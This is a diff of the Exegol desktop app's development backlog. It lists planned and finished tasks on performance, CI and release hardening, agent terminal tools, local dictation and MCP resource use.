+- Read on 2026-12-14 (10 min of 0.6.1): render is not the bottleneck, main p99 ~25 ms, 104 awake `[Stall]` lines (p50 229 ms, max 534 ms), most "no tracked code"
+- [ ] The awake 200-500 ms stalls with "no tracked code": a CPU profile of main
+  (`~/.exegol/profile-startup` covers only the first 15 s) or more `trackTask` wraps to name them
+- [ ] Region times need a `package:local` build (`EXEGOL_REACT_PROFILING=1`): one session with 30+
+  sessions and Company open before choosing the items below
+- [ ] Push events into the stores batched per frame (status, activity, signals, chat updates):
+  one store commit per batch, with a cap and a yield like their 128-item drain
+- [ ] Company chat: Markdown parsed per block, the growing reply appended instead of reparsed,
+  parse off the render path; the transcript virtualized with estimated heights
+- [ ] A deep review of what else to split: which components read the whole `agents` map, which
+  polls run for hidden panes, effects that run per frame; write the findings and the fixes as
+  sub-items here
+- [ ] Written rules in CLAUDE.md: nothing proportional to the transcript in render, animations
+  stop when nothing runs, polls notify only on change and slow when hidden or unfocused
+- [ ] Before and after numbers in `RESEARCH/BENCHMARKS.md`
+
+### T238: CI, supply chain and release hardening `added: 2026-12-07`
+**Priority**: P1 | **Effort**: M | **Source**: `RESEARCH/GENTLE_SHELL_GPUI_2026_12.md`.
+- [ ] Every action pinned to a commit SHA with its version as a comment; `permissions: contents:
+  read` by default and write only on the job that needs it; `persist-credentials: false` on every
+  checkout; confirm no `pull_request_target`
+- [ ] `zizmor` (pinned) in CI with each accepted finding explained in its config
+- [ ] Dependency checks: a vulnerability scan of `bun.lock` (osv-scanner or similar) on PRs, main
+  and weekly; lockfile sources only from the registry (no git or tarball urls)
+- [ ] Dependabot (npm, cargo, actions) with a 7 day cooldown and minor and patch grouped
+- [ ] CODEOWNERS on `.github/`, `electron-builder`, packaging and signing scripts, the updater,
+  `preload/` and `capabilities.json`, native `build.rs`
+- [ ] A PR risk note listing touched sensitive paths and new install scripts or binaries
+- [ ] Release: the tag must equal `apps/desktop/package.json` version or the workflow fails; a
+  `workflow_dispatch` dry run that builds every artifact and publishes nothing; check all
+  expected files before publishing
+- [ ] Update signing, owner's part: make the key (`scripts/update-signing.ts keygen`), put the
+  public half in `UPDATE_PUBLIC_KEY`, add the `EXEGOL_UPDATE_KEY` secret, and sign + upload the
+  `.sig` in the macOS release steps and in `linux.yml` / `windows.yml` (RELEASE.md, step 8)
+- [ ] Branch protection settings for the owner to apply, written in `docs/GUIDES/RELEASE.md`
+
+### T239: Review per hunk before the agent writes (analysis first) `added: 2026-12-07`
+**Priority**: P3, parked | **Effort**: analysis S, build L | **Source**: their change review.
+> Antonio 2026-12-07: lowered. He reviews in the PR or checks the deploy; agent collisions are already covered by worktrees, the claim guard and the message chain cap. Revisit if per-change review becomes a need.
+The CLIs write files themselves, so Exegol cannot hold a write the way an RPC host can.
+- Analysis written: `RESEARCH/HUNK_REVIEW_2026_12.md` (proposal and three questions)
+- [ ] After the fact for every CLI: the turn diff (T142's chip) with per hunk revert and a comment
+  sent to the session as one message
+
+### T240: Generative UI through an MCP tool `added: 2026-12-07`
+**Priority**: P2 | **Effort**: M per kind | **Source**: their `gentle_ui`.
+Pilot built (checklist, form and table in a floating window, `RESEARCH/GENERATIVE_UI_2026_12.md`);
+first live try addressed (movable, centered, fits its content, project header).
+- [ ] Antonio tries the redesigned window and the table kind
+- [ ] Diagram
+- [ ] HTML kind only in a sandbox (no network, CSP, own partition), like the Files preview
+- [ ] Keep shown UIs in the session's history (decide after the pilot)
+- [ ] A Company placement once its visual style is settled
+
+### T242: Smaller ideas from gentle-shell-gpui `added: 2026-12-07`
+**Priority**: P3 | **Effort**: each S-M | **Source**: `RESEARCH/GENTLE_SHELL_GPUI_2026_12.md`.
+- [ ] `exegol` CLI verbs with `--json`: list projects and sessions, open a terminal or agent tab
+  in a folder, switch project
+- [ ] A leader key with a which-key panel, and rebinding in Settings by pressing the keys, with
+  conflicts named
+- [ ] Files and diffs in size tiers ("Load anyway" past a soft limit, no syntax colors past 8 MB)
+- [ ] Git refresh driven by a tool call that touched files (at most every 1.5 s, once at turn
+  end) and `--no-optional-locks` on every status read (with T185.10)
+- [ ] A diagnostics recorder on demand: one line a second with CPU, RSS, renders per view and
+  each session's process tree, attachable to a bug report
+- [ ] Notices: repeats from one session collapse to `×N`
+- [ ] First run that installs missing CLIs with a live log and a terminal for `sudo` steps (with
+  the onboarding wizard)
+- [ ] Agents on WSL, a VM or a container behind a command prefix (with T229)
+
+### T233: Terminal tools for agents `added: 2026-12-04`
+**Priority**: P2 | **Effort**: M-L | **Source**: Rex's agent skill, `RESEARCH/REX_2026_12.md`.
+An agent can drive a browser pane but not a terminal: it cannot start a dev server beside it and
+wait until it listens, or run the tests in a split and read the failures.
+- [ ] MCP tools (and `exegol-agent`): open a shell pane or tab beside the agent's own (in its
+  folder or worktree, without taking the focus), type a command, read the screen (the headless
+  emulator's text, capped, under an untrusted wrapper), wait for a text or the command's end
+  (OSC 133 or the prompt), close only what it opened
+- [ ] Reuse the browser model: `openedBy`, a driver lease, the person's take-over, `pane_busy` for
+  another agent; read/plan modes read only
+- [ ] Guards: never type into an agent session or a pane the person typed in recently; no input
+  while a dialog or a password prompt is on screen; logs say tool, pane and outcome, never the
+  command or the screen
+- [ ] Words in `EXEGOL_INSTRUCTIONS` on when to use it instead of the agent's own shell tool
+
+### T234: Program Resume Protocol (OSC 7577) for shells `added: 2026-12-04`
+**Priority**: P3 | **Effort**: M | **Source**: `RESEARCH/REX_2026_12.md` (spec rev 0.5).
+When the sidecar is lost a plain shell comes back empty in its folder; a program that reports its
+resume command (nvim with a session file, Pi from 1.6.1, Claude Code if #112408 lands) could come
+back too.
+- [ ] A token per PTY in its env; verify `mac` (SHA-256 of the body, `:`, token), the 60 s
+  `time` window, no older report for the same pid, the owning pid alive under that PTY (with its
+  start time); clear on the owner's exit with a short grace at shutdown; never store env
+- [ ] Records kept with the agent row (argv, cwd), resumed through the user's shell by the
+  existing auto-resume, once, only under a trust rule per program; plain shells only, agent
+  sessions keep their own resume
+- [ ] Decide the trust rules and where the person sees and edits them; shown commands escaped
+- [ ] Later: report Exegol's own resume for a CLI typed in a shell (`launched_in_shell`)
+
+### T235: OSC 7501 details Exegol drops `added: 2026-12-04`
+**Priority**: P3 | **Effort**: S | **Source**: `RESEARCH/REX_2026_12.md`.
+- [ ] `msg` (base64, single line): the reason a program is blocked, on its attention item, never
+  logged
+- [ ] `error` as its own outcome (a failed look) instead of `done`
+- [ ] `kind=auth` (a login or token) apart from a question or an approval
+
+### T213: Restructure Project and Monitor into app-wide and per-project views `added: 2026-11-04`
+**Priority**: P1 | **Effort**: L | **Source**: 2026-10-27 audit of the 10 sections (below) and
+[`RESEARCH/COMPETITIVE_UPDATE_2026_11.md`](./RESEARCH/COMPETITIVE_UPDATE_2026_11.md). Design first;
+decide per section keep / move to app-wide / hide / remove before building.
+
+Audit (2026-10-27, real DB read-only): only History (288 sessions) and Scoring (147 scores) are in
+use; Prompts, Memory, Pipelines, Parallel Runs, QA Tests, Token Usage and Budgets have 0 rows,
+Knowledge is initialized in no project. Every section is filtered by the active project. All renderer
+tRPC calls resolve; no section has a renderer test (backend tests exist for most).
+Memory and Knowledge were retired for notes since (T217, 0.6.0): only the other sections are left to decide.
+- [ ] App-wide by nature, today inside a project: system metrics + PTY memory, dev servers of all
+  projects, model price table, the Skills library, the scheduler (no UI at all)
+- [ ] Need both views: Token Usage + Budgets, Scoring (compare CLIs across projects)
+- [ ] Unused and costly to keep: Pipelines, Parallel Runs (only Cmd+Shift+N, no button), QA Tests,
+  Prompts. Decide keep, hide or remove
+- [ ] Command Palette has no "Go to <section>" entries
+
+Design approved 2026-11-05 (prototype artifact "Exegol: nueva estructura de vistas"). Phases 1-6
+(top bar, GitHub in the bar, Monitor > Usage, Company, chat panel, project signals) shipped:
+`TASK_COMPLETED/2611.md`, 2026-11-04 and 2026-11-05. Left from them:
+- [ ] Usage follow-ups: merge `usage_limits` (setting) into `budgets` (needs a table rebuild, the
+  project column is NOT NULL; 0 budget rows in the real DB today); budget windows are UTC, usage days are local
+- [ ] Company chat follow-ups: `terminalTurns` and `parseTerminalToChat` stay apart for now (one cuts
+  by turn boundary, the other guesses roles from prompts) and could share a base; persist the Codex
+  hook session id (`storeHookSessionId` is Claude only), so a Codex chat works before its next event
+- [ ] Company `desk-facts` runs git status, lsof and ps every 60 s: mark folders dirty on tool_use or
+  a turn boundary and read only those
+- [ ] One chat source per provider in the history providers, in place of PROVIDERS, STORES and the
+  agy branch in `session-chat.ts`, with one `chatTarget(agent)`
+- [ ] SQLite and transcript parsing for the chat move off the main thread; stat before reading
+- [ ] Cap the chat history held in the renderer and shorten its gcTime
+- [ ] Gate the 2 s dialog poll once proven safe
+- [ ] Later, rooms as group chats (bloks model: @mention wakes an agent, max hops per human
+  message, held mentions shown, not dropped)
+
+### T212: Find widget in the terminal file window ignores Esc and its close button `added: 2026-11-04`
+**Priority**: P1 | **Effort**: S | **Source**: user, 2026-11-04 (screenshot). A file opened from a
+terminal path click (`TerminalFileWindow`, read-only `CodeViewer`), Cmd+F opens Monaco's find
+widget; Esc does nothing and the close (X) button does not respond, so the widget can't be closed.
+Not reproduced yet. Suspects to check: the window's `onKeyDown` Escape handler and the header's
+pointer capture (`startDrag` in `TerminalFileWindow.tsx`), the capture-phase keydown listeners
+(`EndedSessionLauncher`, `use-launcher-keys`, `use-dictation`, `CloseConfirmHost`) and Monaco's
+focus inside a read-only editor. Also check the Files pane's find widget behaves.
+- [ ] Reproduce, fix, and a test for the Escape path
+
+### T210: Compact project list with search and filters `added: 2026-10-27`
+**Priority**: P2 | **Effort**: S | **Source**: user, 2026-10-27 (screenshot of the projects view
+with 28 projects). `ProjectList.tsx` renders one large card per project in a 1-3 column grid
+(`ProjectList.tsx:222`), so only ~18 fit on screen and finding one means scrolling. Compact
+cards and search shipped 2026-11-07, filters and sort 2026-12-29 (`TASK_COMPLETED/2612.md`).
+- [ ] Arrow keys between the cards, in the order shown (filters, sort and the Cmd+n badges are done)
 
 ### T208: Database pane (SQLite and Postgres first) `added: 2026-10-13`
 **Priority**: P2 | **Effort**: L | **Source**: user idea 2026-10-13. Survey of the user's projects
@@ -330,7 +548,9 @@ error, prefer `--id`) 0.9 s, navigated; `axe type` filled Safari's address field
 2. Simulator pane. ~~MVP~~ shipped on `feat/simulator-pane` (`TASK_COMPLETED/2610.md`): device
    picker, boot/shutdown, live view (`axe stream-video` parsed in main, frames over IPC, no port),
    tap, swipe, typing, Home, screenshot, Open in Simulator.app; module `main/simulator/`.
-   Pending: install and launch the built app (with item 1), rotation, verify the pane live.
+   Pending: install and launch the built app (with item 1), rotation, verify the pane live (typing
+   and Home too), and try AXe 2.4: it fixes memory that grows during `stream-video --format mjpeg`,
+   which is what the pane runs; then decide a minimum version.
    Agent tools on the Exegol MCP (reuse `main/simulator/`), mirroring the browser ones: `sim_screenshot`, `sim_describe` (accessibility tree with refs), `sim_tap`, `sim_type`,
    `sim_swipe`, `sim_button`, `sim_launch`, `sim_logs`; driver / take over / wait for user like
    `browser/control.ts`
@@ -357,227 +577,156 @@ the keyboard during a `spark pull all` (only a reboot fixed it). Items 1-5 and 7
    queue
 
 ### T201: Local voice dictation `added: 2026-10-07`
+> Absorbed T214 (dictation accuracy) on 2026-12-01; speech out is T222.
 **Priority**: P1 | **Effort**: L | **Source**: user request 2026-10-07. Speech to text that runs
 on the machine (no audio leaves it), typed into the focused pane.
 
-1. ~~Phase 1, models + storage~~: shipped on `feat/models-and-storage` (`TASK_COMPLETED/2610.md`):
-   `main/models/` catalog + resumable verified downloads, Settings > Models and Settings > Storage.
-2. ~~Phase 2, dictation~~: shipped on `feat/voice-dictation` (`TASK_COMPLETED/2610.md`):
-   sherpa-onnx-node in a utilityProcess, mic permission, overlay, focused-pane insert, history,
-   toggle and hold-to-talk shortcut, status bar mic. Not checked live yet.
-   - Verify dictation on the real AppImage/.deb before release: the Linux addon's RUNPATH is
-     `$ORIGIN` (the .so files sit beside it in `app.asar.unpacked`, so no `LD_LIBRARY_PATH`),
-     checked on the npm tarball only
-3. Later:
-   - ~~Global Claude/Codex hooks scoped to Exegol sessions~~: shipped on `fix/scope-global-hooks`
-     (`TASK_COMPLETED/2610.md`). Not checked live
+Phases 1 (models + storage) and 2 (dictation) and the scoped global hooks shipped
+(`TASK_COMPLETED/2610.md`). Left:
+
+1. Verify dictation on the real AppImage/.deb before release: the Linux addon's RUNPATH is
+   `$ORIGIN` (the .so files sit beside it in `app.asar.unpacked`, so no `LD_LIBRARY_PATH`),
+   checked on the npm tarball only
+2. Later:
    - Whisper through whisper-server (whisper.cpp, Metal) for faster Whisper on Apple Silicon
    - Apple SpeechAnalyzer on macOS 26+ as a no-download engine
    - Silero VAD (sherpa-onnx, verified download) for the phrase cuts; the energy VAD cuts them now
    - Numbers-as-words post-processing for Parakeet ("twenty five" to "25")
-   - "Agents that talk": text to speech for agent replies, Kokoro-82M (Apache-2.0, sherpa-onnx
-     has it) as the candidate
+   - Phonon-2 (Fermion Research, not Gradium's Phonon): English only, 164 MB, CC-BY-4.0, reduced
+     from Parakeet TDT 0.6B v3, which the catalog already has. Its own runtime (MLX, Core ML, CPU),
+     no sherpa-onnx support found. Its numbers are its own. Bench it on T214's clips before adding
+     it. Gradium's speech to text is a cloud API, and dictation stays on the machine
 
-### T153 — Project Awareness Engine `added: 2026-07-04`
-> Merged from T132 (automations catalog, `added: 2026-07-04`), T186 (Owl Phase 1), T187 (Owl
-> Phase 2) and T159 (embedded inference backend) on 2026-10-04. T153 itself was added 2026-07-07.
+#### Accuracy (was T214, `added: 2026-11-05`, merged 2026-12-01)
+**Priority**: P2 | **Effort**: M | **Source**: read of Infatoshi/phonon (GPL-3.0, a dictation app, unrelated to Gradium's Phonon TTS or Fermion's Phonon-2) and anomalyco/hex (MIT). Their numbers are theirs, unverified. First correct about 30 clips with `scripts/dictation-review.ts`: without references none of this can be measured.
+- [ ] Silero VAD through sherpa-onnx's `Vad` instead of the fixed `SPEECH_RMS` gate in `phrases.ts`, against an adaptive floor + 12 dB; bench both on clips attenuated by 12 dB. Keep the phrase cuts: whole-clip decoding lost text on long clips
+- [ ] "Heard as" aliases after decoding, in `cleanDictation` and the vocabulary settings, for models with no vocabulary path (Whisper, Canary, Nemotron); `parseVocabulary` treats `,` `/` `:` as spaces, so it needs its own syntax
+- [ ] Raw capture test: `capture.ts` turns on echo cancellation, noise suppression and auto gain. Record raw and processed pairs behind a dev flag; `SPEECH_RMS` assumes auto gain
+- Skipped, with reasons in `docs/TASK_COMPLETED/2611.md`: Metal/GGUF, CoreML, more threads, LLM refiner, full pass at stop
 
-**Priority**: P2 — **Wave 3 headline candidate** (do NOT start before Wave 2.6 exit criteria) | **Effort**: L (phased) | **Source**: original idea (Antonio) + design analysis 2026-07-07 + **reference implementation studies: `RESEARCH/CODEBASE_MEMORY_MCP_2026_07.md` + `RESEARCH/COCOINDEX_2026_08.md`** (adopt: two-tier mtime/hash freshness, logic fingerprint per collector, model-id in cache keys, ownership-based reconcile, macOS watcher-recreation loop, AST-derived FTS terms, source views for context packs; verdict: patterns yes, crate no) (adopt: index_coverage honesty table, FILE_CHANGES_WITH co-change drift, detect_changes hop-risk, source_hash caching, min-cosine multi-keyword recall; design spike must evaluate shelling out to the tool's CLI vs building file-level indexing in-house)
+### T231: Agent browser leftovers `added: 2026-10-05`
+**Priority**: P2 | **Effort**: S-M each | **Source**: `feat/agent-browser` (2026-10-05); was a section
+of the Priority Order until 2026-12-01. Its live checks are under Verify live.
+- Browser panes stay mounted only for the 3 kept projects (an agent in a kept hidden project
+  drives its pane unseen; verify live that a page focused at the switch gets no more keys).
+  Beyond those an agent gets a floating window (opened without focus). Better model: main owns a WebContentsView per agent browser pane in the
+  project partition, and the renderer attaches it when the pane is visible, so switching project
+  never tears the page down.
+- The network guard applies only while the agent is acting (15s after its last action): a
+  script it ran with browser_eval could send data later. Consider keeping the guard on while eval
+  is allowed, or a CSP.
+- Clear a project's partition (cookies, storage) when the project is deleted.
+- Follower views of the floating Sizes compare are not registered (only the leading one).
 
-**Why**
-- A lightweight per-project local worker that maintains living code memory, detects small
-  health signals, and prepares context for big agents. Directly deepens the uncontested
-  moat: **cross-provider shared brain** — Claude/Codex/Gemini/Aider all consume one
-  project memory no first-party vendor can replicate. Local-first (code never leaves the
-  machine for the awareness layer) = privacy + zero-subscription pitch.
-- ~65% of the plumbing already shipped: knowledge node (T140), memory store + salience v2
-  (T126), Exegol MCP server (T145), scheduler engine, resource monitor (T143),
-  NotificationBus/Attention Inbox (T124/T141). Build as **evolution of
-  `.exegol/knowledge/`**, never a parallel `.project-ai/` system.
+### T229: Remote workers in sandboxes (analysis first) `added: 2026-11-20`
+**Priority**: P3 | **Effort**: analysis, then to size | **Source**: `RESEARCH/REMOTE_WORKERS_SANDBOXES_2026_11.md`
 
-**Scope — phased (trust is one-shot: 2-3 false positives kill the Health Inbox)**
-- **Phase 1 — deterministic signals, NO LLM** (absorbs T132 automations catalog):
-  git/fs watcher → stale TODOs (grep + git blame), branches without PR (git + gh), outdated
-  deps (manifest parse), doc-mention vs manifest mismatch (e.g. README says Prisma, deps
-  have Drizzle), **git co-change coupling** (codebase-memory-mcp formula: 6-month `git log
-  --name-only`, skip commits >20 files, ≥3 co-changes, `score = co_count / min(a,b)`,
-  threshold 0.3 → "you changed A; B co-changes 78% and wasn't touched"). Watcher = cheap
-  adaptive git poll (`rev-parse HEAD` + `status --porcelain`, 5s + 1s/500 files, cap 60s)
-  plus our OSC/afterCommit hooks for intra-session reaction. Deliver via NotificationBus →
-  **Project Health Inbox** (severity + confidence + mandatory evidence: file/line/fragment).
-  Near-100% precision before any model opines.
-  - From T132: a template catalog over `scheduler/engine` ("daily summary", "scan vulns", "add
-    test coverage", "triage TODOs"), each run delivered via NotificationBus (T124) with empty
-    results suppressed, one-click enable from Project → Tasks. Needs a scheduler UI first: none
-    since 274e611 (SchedulerSection deleted); create/edit/toggle/run and the `scheduler.*` router
-    are there, no renderer hooks (was T185.11/T185.1). `maxTokenBudget` is stored but not
-    enforced: it needs a per-agent token source (nothing writes per-agent `token_usage` rows).
-  - From T186 (Owl Phase 1, kills the manual "what have I not seen?" scan across active repos):
-    port the cli-proman collector commands (`status`, `git-status`, `wip`, `blocked`, `review`,
-    `next`...) as deterministic per-repo collectors → facts JSON; scheduler (interval/on-wake)
-    over registered repos (start: the maintainer's active repos); SQLite store with per-item
-    seen/unseen marks; raw digest view in the UI. Read-only toward repos, writes only its own store.
-- **Phase 2 — embedded local model**: per-file memory (purpose, exports, internal deps)
-  for changed files only, 1-3 files per cycle → file_index → **context pack** injected at
-  agent spawn. Schema (proven by codebase-memory-mcp): `qualified_name` stable key,
-  `file_hashes(sha256, mtime_ns, size)` staleness ledger, **`index_coverage` honesty table**
-  (rows for partially-indexed files — the pack never pretends completeness), **`source_hash`
-  caching** for AI summaries (regenerate only on input-hash mismatch). Micro-task queue with
-  budget; pause on high CPU/RAM/battery (resource monitor gates). Modes: Off / Light
-  (deterministic only) / Balanced (1.7B) / Deep (4B+). Memory recall side-upgrade:
-  **min-cosine multi-keyword** in `memory/store.ts` (all query terms must match, not average).
-  - From T187 (Owl Phase 2): turn the collector facts into notable-or-noise + priority + 1-2 line
-    summaries; seen items go quiet, unseen insist. The model only ever sees structured facts,
-    never raw diffs; every digest line carries verifiable facts (SHA, PR#, timestamp). Model
-    bake-off here (Qwen3 4B, SmolLM3-3B, Gemma 3 4B); `nomic-embed-text` stays embeddings-only.
-  - From T159: the runtime is the `llama-server` sidecar below, not an in-process backend (T159's
-    node-llama-cpp plan contradicted that decision and was dropped). Kept from it: GGUF download
-    management, a single-flight queue with priorities (interactive UI > background digest), a
-    ~2.5-3 GB RAM budget for 4B Q4, and backend swap as config, not rewrite.
-- **Phase 3 — semantic doc↔code drift** (README says 7-day expiry, sessionConfig uses 30):
-  high confidence threshold, always "suggestion" until track record accumulates,
-  `needs_human_review` flag.
+Not decided. A worker takes one backlog task, works in a sandbox outside the machine, opens a PR and is destroyed on merge; the project's main session reviews and integrates. Antonio's doubt (2026-11-20): as it stands it adds work and a dependency without a clear gain in quality or speed. To reopen with a clearer idea of the benefit, together with T230.
+- Answer first the five questions that close the research (what a remote worker gives over a local session, review cost on the main session, whether the image-based setup of the other project is enough, whether a local OS sandbox is, which projects qualify)
+- Cheap test with no code in Exegol: one sandbox, one real task of a web project, opened from an Exegol terminal, through to the PR
+- If it goes on: a recipe per project (create, enter, destroy), no provider SDK; the PR as the done signal through PR watch; a short-lived token for one repo; destroy on merge and a warning for idle sandboxes
+- Accepted for a first version: no chat, inbox or agent messages in the worker
 
-**MCP integration (key differentiator — extends T145 Exegol MCP server)**
-- New tools on the existing token-authenticated socket: `project_context_get` (context
-  pack: purpose, modules, key files, open observations, recent changes),
-  `health_inbox_list` (open signals), `project_activity_recent` (bridge to `activities`/
-  oplog: what agents did recently in this repo)
-- Observations feed the memory store (salience/supersession applies); knowledge DIGEST.md
-  refresh consumes the file_index
-- External agents (any of the 14 built-in CLIs) get the shared brain mid-session, not just at spawn
 
-**Execution architecture (decided 2026-07-07)**
-- **Runtime**: llama.cpp `llama-server` binary as an **inference sidecar** (same pattern
-  as the PTY sidecar: pid file, health check, on-demand spawn, idle shutdown 5-10 min
-  frees RAM). NOT in-process node-llama-cpp (1-2GB weights inside Electron main + another
-  napi rebuild dep). Binary ships signed in the .app (~5-10MB/arch).
-- **Client**: single OpenAI-compatible abstraction, base-URL configurable — same code path
-  for embedded llama-server and optional Ollama upgrade (T122's one-abstraction rule;
-  `@ai-sdk/openai-compatible` if T122 lands first)
-- **Structured output**: `response_format: json_schema` (GBNF grammar at decode time) —
-  small model physically cannot emit invalid JSON; zod-validate on receipt anyway
-- **Models** (shortlist verified 2026-07): default **Qwen3 1.7B dense Q4** (~1.2GB,
-  Apache 2.0 — bundling-safe license), Deep mode **Qwen3 4B** (~2.5GB); alternates
-  Phi-4-mini 3.8B (MIT), Llama 3.2. Optional via Ollama: Qwen3-Coder-Next (80B-A3B).
-  Tiny embeddings model (~300MB) for file_index search.
-- **Weights install**: app ships WITHOUT weights → opt-in first-activation download
-  (versioned manifest, pinned SHA256, resumable, `~/.exegol/models/`) → validate via
-  checksum + inference smoke test (schema-valid JSON) → Doctor (T148) check. Engine
-  states: `disabled → downloading → validating → ready`; Phase 1 works with no model.
+### T228: Views canvas, every view of a local web app at once `added: 2026-11-18`
+**Priority**: P2 | **Effort**: M per phase | **Source**: `RESEARCH/VIEWS_CANVAS_2026_11.md`
 
-**Hard rules (from the original proposal — keep)**
-- Never analyzes the whole repo at once; never modifies code; all output JSON-validated;
-  every observation carries evidence; low confidence → suggestion, not alert; budgeted
-  execution; per-project off switch.
-
-**Likely files**
-- New: `apps/desktop/src/main/awareness/` (watcher, task-queue, micro-tasks, inference
-  sidecar client), `resources/bin/llama-server`
-- Extend: `mcp/exegol-tools.ts` (+3 tools), `knowledge/*` (file_index consumer),
-  `agents/spawn-context.ts` (context pack), `notifications/bus.ts` (health signals),
-  `system/doctor.ts` (model check), migrations set (file_index, observations, task queue)
+Phase 1 is built (2026-11-18): the Views pane, routes from page files, sitemap and links, full page captures on a tree canvas.
+- Phase 1 left: see the login hold live; routes of an app with its own router that no link reaches (read its route table); values for routes with params; Windows and Linux
+- Phase 2: notes on a view sent to a session, and agent tools to list and capture views
+- Phase 3: a sitemap made from the tree, and what the sitemap and the app disagree on
+- Phase 4: widths (1920, 768, 375) and a live view at several widths
+- Idea, maybe not needed (2026-12-01): keep a finished pass across restarts. Today the state lives in memory and the captures in `~/.exegol/views` go at quit. It would save the state beside the captures and load it at start. The open question is when an old capture stops being true (the code or the server changed): show it with its date and "Capture again", and run a pass by itself only when the commit changed
 
 ---
 
-### T162 — Agent Links & Rooms `added: 2026-08-12`
-**Priority**: P1 (Wave 3) | **Effort**: M (phased) | **Source**: idea (Antonio 2026-08-12) + `ARCHITECTURE/COUNCIL_BASE.md` (exchange bus) + trinity human-gate patterns + **`RESEARCH/HERDR_2026_08.md` design requirements (2026-08-12): send-and-wait atomic (event cursor captured pre-write), `delivery_not_observed` error distinct from reply timeout, replies KEYED to message id + receiver-session pinning (never satisfied by a state transition or a successor session), reads never clear the human's seen-bit**
+### T227 — MCP processes per session and the load of a full restart `added: 2026-11-12`
+**Priority**: P2 | **Effort**: S to M per option | **Source**: `RESEARCH/MCP_FOOTPRINT_AND_RESTART_LOAD_2026_11.md`
 
-**Why**
-- "Cuando termines avisale a revisor-api" works today only if the agent remembers to call
-  agent_send. A LINK makes Exegol enforce it: deterministic signals (T123) fire the notify
-  at the turn boundary even when the model forgets. Rooms generalize it to multi-agent
-  feedback (A builds, B+C review) — the council preset from COUNCIL_BASE.md.
+A reboot brought back 65 sessions in two minutes: no errors, but the main process blocked twice and 13 shells timed out on their ready marker. Exegol's MCP is one server with a 17 MB bridge per session (0.8 GB of about 16 GB of own memory under the sidecar); the third-party stdio servers each session starts hold 4.9 GB. C1 is done (2026-11-12); the rest wait for Antonio's decisions.
+- C2 and the recovery stage times done (2026-12-09). Left: read the stage times and the load hold on the next reboot with many sessions
+- C3 (decision): a restart resumes only what is on screen, the pinned sessions and the Commander; the rest on demand
+- D3 done (2026-11-12): Edit project > MCP. Left: verify live that a strict session leaves out plugin servers and claude.ai connectors, and whether other CLIs can take a list
+- D4 done (2026-11-12): Processes by session in Monitor > Resources. Left: see it live with real MCP servers named
+- B, the native bridge shared with the claim guard, is T252; A (Streamable HTTP) not recommended
 
-Phases 1-2 (directed links + roles, `agent_link`, w3_002) shipped 2026-08-12 (PR #101), see
-`TASK_COMPLETED/2609.md`. Pending from them: dashboard link UI (link icon on cards), `once:false`
-recurring links live-verify.
+### T247 — Performance review phase 2 `added: 2026-12-09`
+**Priority**: P3 | **Effort**: M per item | **Source**: exegolneondev's performance review (phase 1 shipped in #673)
+- `SerializeAddon.serialize()` still runs on main (25-40 ms a session): #688 spreads it one session per macrotask; off the main thread is still open
+- git2 worktree and oplog calls through `async_task` (a move needs per-repo serialization and revalidation after each await: restore/revert/Undo Turn check then force a checkout, oplog commits pick a parent, the pipeline registers its agent after the snapshot; tried and reverted in #691)
+- `indexer/search.ts`: full load and the `Buffer.byteOffset` bug
+- Views canvas and list virtualization (`@tanstack/react-virtual`); an `agentId -> paneId` index for Dashboard cards
+- Files preview (`main/files-preview/`): two SQLite queries and a realpath per subresource, a handle `openPinned` can leave open, grants never cleared
+- Pipeline diffs keep binaries up to 16 MiB; the speech `audio-cache` holds up to 48 MB; MCP multiplexer and QoS for third-party servers
+- Ring buffers grow on demand instead of 8 MB up front (sidecar bump)
+- A file over 1 MiB adds no lines to a parallel run's diff stat (`computeDiffStat`): git2 treats it as binary (#691)
+- One keyed serial queue in `lib/`: `notes/files.ts` `withLock` and the indexer's per-project chain are copies
+- Sync callers that still read the fallback PATH during the warm-up (app menu hint, kilocode history `resolveCommand`)
+- From the architecture deep dive, measure first: renderer-acked flow control and binary framing (sidecar bump), streaming Markdown by blocks, persisting a stopped terminal from main's `HeadlessEmulator` instead of the renderer's serialize. Not recommended now: a native VT engine, `WebContentsView` hibernation, SIGSTOP of idle agents
 
-**Remaining: Rooms.** N-agent membership; message to a room fans out (one per boundary per
-member); the human sees the thread. Build on T25 messages + a room_id column. COUNCIL_BASE
-exchange-bus MVP only, no headless council executions. Absorbs:
-- T172.4 broadcast / shared session context (the same isolation rules written twice by hand)
-- T183.6 threads survive restart: `inReplyTo` lives only on the in-memory `PendingMessage`;
-  needs a `thread_id` column
+### T249: Ideas from LobeHub `added: 2026-12-14`
+**Priority**: P3 | **Effort**: M each | **Source**: `RESEARCH/LOBEHUB_COMPARISON_2026_12.md`
+(ideas 2 to 4; idea 1 shipped in #695). Read from their docs and site only: their license allows no
+code reuse.
+- [ ] Acceptance per task with evidence: criteria on a pipeline step or a PR, the agent checks each
+  against the running app with the agent browser (`browser_screenshot`, Views), one report per
+  check, accepted or sent back one by one (fits T192's evaluator and T228's Views)
+- [ ] A watched PR that merges closes the inbox thread or task that started it and says so in the
+  thread (`integrations/github/pr-watch.ts` stops today)
+- [ ] Corrections as lessons: a note kind for "the person corrected this" listed first in the
+  session line, with a count of how often it was broken
+- [ ] lobe-tts (MIT): join sentences under ~40 characters to the next in `sentencesOf`
+  (`shared/lib/speech-text.ts`) if the reading notes show Kokoro clipping short ones
 
-**Likely files**
-- `main/agents/agent-messaging.ts` (links + fanout), `mcp/exegol-{protocol,tools}.ts`
-  (+agent_link), migration set wave3, dashboard card link UI, Attention/messages UI
+### T250: Outside text to agents, what #695 and #696 left `added: 2026-12-14`
+**Priority**: P2 | **Effort**: S-M
+- [ ] `agent_send` bodies between the person's sessions get only the control strip: a `message` kind
+  in `lib/untrusted-text.ts`, which changes the injection header, `isEchoingInjection` and pointer
+  mode (`agents/agent-message-injection.ts`)
+- [ ] One check that every MCP tool returns other authors' text under `untrusted_*` (today each
+  tool marks its fields by hand; colab note titles slipped until #696)
+- [ ] `item.url`, `pr.url` and the repo name go outside the GitHub block (from `gh`, low risk)
 
----
+### T226 — Ollama and project search have no caller left `added: 2026-11-07`
+**Priority**: P3 | **Effort**: S | **Source**: simplify pass on the Memory retirement (T217 step 4, part 3)
 
-### T163 — MCP Config Injection: all providers `added: 2026-08-12`
-**Priority**: P1 | **Effort**: S-M | **STATUS: core SHIPPED 2026-08-12** (PR #96 stale-shim proxy + PR #97 codex/opencode/gemini injection; devin + agy wired later, `exegol-mcp-config.ts:408-425`). agy via plugins, the stale-shim gap and the Doctor wiring check are done (`TASK_COMPLETED/2610.md`, 2026-10-04 audit).
